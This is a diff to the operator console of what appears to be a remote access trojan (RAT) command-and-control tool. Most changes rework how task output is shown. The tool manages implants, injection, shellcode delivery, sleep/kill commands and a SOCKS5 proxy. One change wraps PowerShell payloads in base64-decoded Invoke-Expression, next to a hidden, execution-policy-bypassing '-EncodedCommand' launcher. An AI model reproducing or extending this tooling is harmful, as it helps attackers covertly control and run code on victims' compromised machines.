@@ -76,6 +76,9 @@ class RatsMixin:
         if not resp: return None, None
         task_id = resp.json().get("id", "?")
         if not wait:
+            display = module_id
+            if hasattr(self, '_task_monitor'):
+                self._task_monitor.watch(task_id, target, display)
             return task_id, None
         start = time.time()
         while time.time() - start < timeout:
@@ -484,7 +487,9 @@ class RatsMixin:
         info(f"Command: {command}")
 
         if not wait:
-            info(f"Run  {grey(f'output {task_id}')}  when complete")
+            if hasattr(self, '_task_monitor'):
+                self._task_monitor.watch(task_id, self.active_rat, command)
+            info(f"Output will appear when complete")
             return
 
         info("Waiting for output…")
@@ -499,7 +504,7 @@ class RatsMixin:
                 print_output(t.get("output", ""))
                 return
 
-        warn(f"Timed out after {timeout}s — run:  output {task_id}")
+        warn(f"Timed out after {timeout}s — output will appear when complete")
 
     # ── tasks ─────────────────────────────────────────────────────────────────
 
@@ -529,45 +534,79 @@ class RatsMixin:
 
     # ── output ────────────────────────────────────────────────────────────────
 
-    def do_output(self, arg):
-        """output <task_id>  —  Show full output of a task"""
-        task_id = arg.strip()
-        if not task_id:
-            err("Usage: output <task_id>")
+    def _output_prompt(self, rat_id):
+        """Build user@host prompt string from a rat_id."""
+        try:
+            decoded = base64.b64decode(rat_id).decode(errors="replace")
+            parts   = decoded.split(":")
+            user = parts[2] if len(parts) > 2 else "user"
+            host = parts[3] if len(parts) > 3 else "host"
+        except Exception:
+            user, host = "user", "host"
+        return f"{green(user)}@{cyan(host)}"
+
+    def _print_task(self, t, prompt_str):
+        """Print a single task in shell transcript format."""
+        display = t.get("display") or t.get("module_id") or "?"
+        ts      = fmt_ts(t.get("scheduled_at"))
+        print(f"\n  {prompt_str} {bold('$')} {display}  {grey(ts)}")
+        if not t.get("completed_at", 0):
+            print(f"  {grey(f'[{task_status(t)}]')}")
             return
+        output = t.get("output", "")
+        if output:
+            for line in str(output).splitlines():
+                print(f"  {line}")
+        else:
+            print(f"  {grey('(no output)')}")
+
+    def do_output(self, arg):
+        """output [all | #]  —  Show latest task output (or 'all' for full transcript)"""
+        parts = arg.strip().split()
+        show_all = parts and parts[0].lower() == "all"
+
+        if show_all:
+            rat_ref = parts[1] if len(parts) > 1 else ""
+        else:
+            rat_ref = parts[0] if parts else ""
+
+        # Resolve rat
+        if rat_ref:
+            if rat_ref.isdigit():
+                idx = int(rat_ref)
+                if idx >= len(self.rat_cache):
+                    err(f"Index {idx} out of range — run 'rats' to refresh")
+                    return
+                rat_id = self.rat_cache[idx]
+            else:
+                rat_id = rat_ref
+        else:
+            if not self._need_rat(): return
+            rat_id = self.active_rat
+
         s, url = self._session()
         if not s: return
 
-        if self.active_rat:
-            resp = check(s.get(rat_url(url, self.active_rat, "tasks")))
-            if not resp: return
-            tasks = resp.json()
-        else:
-            resp = check(s.get(f"{url}/api/rats"))
-            if not resp: return
-            tasks = []
-            for r in resp.json():
-                r2 = check(s.get(rat_url(url, r["id"], "tasks")))
-                if r2:
-                    tasks.extend(r2.json())
-
-        t = next((x for x in tasks if x["id"] == task_id), None)
-        if not t:
-            err(f"Task '{task_id}' not found")
+        resp = check(s.get(rat_url(url, rat_id, "tasks")))
+        if not resp: return
+        tasks = sorted(resp.json(),
+                       key=lambda t: t.get("scheduled_at", 0))
+        if not tasks:
+            info("No tasks for this rat.")
             return
 
-        display = t.get("display") or t.get("module_id") or "?"
-        print(f"\n  {bold('Task')}  {cyan(t['id'])}")
-        print(f"  {'─' * 55}")
-        for k, v in [
-            ("Description", display),
-            ("Status",      task_status(t)),
-            ("Scheduled",   fmt_ts(t.get("scheduled_at"))),
-            ("Retrieved",   fmt_ts(t.get("retrieved_at"))),
-            ("Completed",   fmt_ts(t.get("completed_at"))),
-        ]:
-            print(f"  {grey(k+':'):<24} {v}")
-        print_output(t.get("output"))
+        prompt_str = self._output_prompt(rat_id)
+
+        if show_all:
+            print(f"\n  {bold('Session transcript')}  {cyan(rat_id[:24])}")
+            print(f"  {'─' * 60}")
+            for t in tasks:
+                self._print_task(t, prompt_str)
+        else:
+            # Show most recent completed task, fall back to most recent overall
+            completed = [t for t in tasks if t.get("completed_at", 0)]
+            t = completed[-1] if completed else tasks[-1]
+            self._print_task(t, prompt_str)
 
     # ── modules ───────────────────────────────────────────────────────────────
 
@@ -624,7 +663,7 @@ class RatsMixin:
             ok("Completed")
             print_output(output)
         else:
-            warn(f"No response — run:  output {task_id}")
+            warn(f"No response yet — output will appear when complete")
 
     # ── sleep ─────────────────────────────────────────────────────────────────
 
@@ -646,7 +685,7 @@ class RatsMixin:
             ok(output)
         else:
             info(f"Task queued  ({grey(task_id)})  — rat will apply on next beacon")
-            info(f"Check result:  output {task_id}")
+            info(f"Output will appear when complete")
 
     # ── die ───────────────────────────────────────────────────────────────────
 
@@ -706,7 +745,7 @@ class RatsMixin:
         if output is not None:
             ok(output)
         else:
-            warn(f"No response — run:  output {task_id}")
+            warn(f"No response yet — output will appear when complete")
 
     # ── shellcode (inline encrypted delivery) ─────────────────────────────────
 
@@ -826,7 +865,7 @@ class RatsMixin:
             print(output)
         else:
             ok(f"Inject dispatched  {grey(task_id)}")
-            info(f"Check result:  output {task_id}")
+            info(f"Output will appear when complete")
 
     def complete_inject(self, text, line, begidx, endidx):
         parts = line.split()
@@ -895,13 +934,21 @@ class RatsMixin:
     def _encode_ps(self, ps1_path, invocation):
         """Build a PS command from a PS1 file + invocation.
 
-        In ps mode (powershell_clr): returns raw script for direct CLR execution.
+        In ps mode (powershell_clr): base64-encodes the script and wraps it
+        in Invoke-Expression so the hosted CLR receives a single clean command
+        with no braces or special characters that could break the scriptblock
+        wrapper in the runspace pipeline.
         In cmd mode (os_shell): returns powershell -EncodedCommand wrapper.
         """
         content = Path(ps1_path).read_text(encoding="utf-8", errors="replace")
         script  = content + "\n" + invocation
         if self._get_rat_mode() == 'ps':
-            return script
+            b64 = base64.b64encode(script.encode("utf-8")).decode()
+            return (
+                "Invoke-Expression"
+                " ([System.Text.Encoding]::UTF8.GetString("
+                f"[System.Convert]::FromBase64String('{b64}')))"
+            )
         enc_cmd = base64.b64encode(script.encode("utf-16-le")).decode()
         return f"powershell -w hidden -ep bypass -EncodedCommand {enc_cmd}"
 
@@ -1202,7 +1249,7 @@ class RatsMixin:
         if output is not None:
             ok(output)
         else:
-            warn(f"No response — run:  output {task_id}")
+            warn(f"No response yet — output will appear when complete")
 
     # ── SOCKS5 proxy ─────────────────────────────────────────────────────────
 
